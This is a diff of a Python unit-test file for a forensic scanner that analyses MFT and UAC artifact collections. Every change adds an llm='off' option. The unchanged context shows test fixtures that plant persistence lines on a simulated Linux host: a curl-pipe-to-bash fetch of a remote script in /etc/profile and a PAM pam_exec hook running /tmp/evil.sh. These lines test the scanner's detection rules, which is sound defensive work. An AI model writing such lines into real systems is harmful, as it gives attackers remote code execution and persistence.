@@ -85,7 +85,7 @@ class CoreTests(unittest.TestCase):
                     "SourceFile": r"C:\$MFT",
                 })
             result = scan(ScanOptions(input_dir=root, case_dir=Path(tmp) / "case",
-                                      name="MFT", tools="off"))
+                                      name="MFT", tools="off", llm="off"))
             mft = [r for r in result.graph_data["records"] if r["artifact"] == "MFT"]
             self.assertEqual(len(mft), 1)
             self.assertEqual(mft[0]["path"], r"C:\Users\alice\Downloads\invoice.exe")
@@ -129,7 +129,7 @@ class CoreTests(unittest.TestCase):
                 encoding="utf-8",
             )
             result = scan(ScanOptions(input_dir=root, case_dir=Path(tmp) / "case",
-                                      name="UAC", tools="off"))
+                                      name="UAC", tools="off", llm="off"))
             data = result.graph_data
             self.assertEqual(data["meta"]["hosts"], ["linux-test"])
             self.assertTrue(any(n["label"] == "alice" for n in data["nodes"] if n["kind"] == "User"))
@@ -320,7 +320,7 @@ class CoreTests(unittest.TestCase):
             (root / "[root]/etc/profile").write_text("curl http://198.51.100.25/a.sh | bash\n", encoding="utf-8")
             (root / "[root]/etc/pam.d/sshd").write_text("auth optional pam_exec.so /tmp/evil.sh\n", encoding="utf-8")
             result = scan(ScanOptions(input_dir=root, case_dir=Path(tmp) / "case",
-                                      name="UAC Advanced", tools="off"))
+                                      name="UAC Advanced", tools="off", llm="off"))
             data = result.graph_data
             rules = {f["rule_id"] for f in data["findings"]}
             for expected in (
@@ -370,7 +370,7 @@ class CoreTests(unittest.TestCase):
                     "IsDirectory": "False", "IsAds": "False", "HasAds": "False",
                 })
             result = scan(ScanOptions(input_dir=root, case_dir=Path(tmp) / "case",
-                                      name="MFT Explorer", tools="off"))
+                                      name="MFT Explorer", tools="off", llm="off"))
             data = result.graph_data
             self.assertEqual(len(data["mft"]), 4)
             self.assertEqual(len(data["mft_meta"]["schema"]), 22)
@@ -438,6 +438,7 @@ class CoreTests(unittest.TestCase):
                 case_dir=Path(tmp) / "case",
                 name="Mini",
                 tools="off",
+                llm="off",
             ))
             data = result.graph_data
             self.assertGreater(data["meta"]["counts"]["nodes"], 5)
